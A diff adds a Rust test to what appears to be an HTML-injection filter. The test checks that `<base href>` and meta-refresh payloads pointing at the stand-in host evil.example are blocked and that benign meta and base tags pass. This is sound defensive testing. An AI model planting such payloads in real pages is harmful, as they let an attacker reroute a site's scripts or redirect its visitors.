@@ -45,6 +45,40 @@ fn event_handlers_as_the_tokenizer_reads_them() {
     }
 }
 
+/// `<base href>` moves the page's relative URLs (scripts too) to another host; a meta
+/// refresh with a URL navigates. A template's `<base target>`, its content type and an
+/// automatic reload are neither.
+#[test]
+fn base_href_and_meta_refresh() {
+    let w = Inspector::new();
+    for (loc, attack) in [
+        ("query:q", "<base href=//evil.example/>"),
+        ("query:q", "<BASE dsfds HREF / ="),
+        (
+            "json.body",
+            "<p>hi</p><base href=\"https://evil.example/\">",
+        ),
+        (
+            "query:q",
+            "<meta http-equiv=\"refresh\" content=\"0;url=https://evil.example/\">",
+        ),
+        (
+            "body:payload",
+            "<meta http-equiv=\"refresh\" content=\"0; http://evil.example/?</a>",
+        ),
+        ("body:var", "<meta http-equiv=\"refresh\""),
+    ] {
+        blocks(&w, loc, attack);
+    }
+    for legit in [
+        "<base target=_blank><p>Links open in a new tab.</p>",
+        "<meta http-equiv=Content-Type content=\"text/html; charset=utf-8\">",
+        "<meta http-equiv=refresh content=600><p>Live scores</p>",
+    ] {
+        passes(&w, "json.template", legit);
+    }
+}
+
 /// An SVG animation that writes script into an event handler attribute; animations of
 /// presentation attributes are drawings.
 #[test]
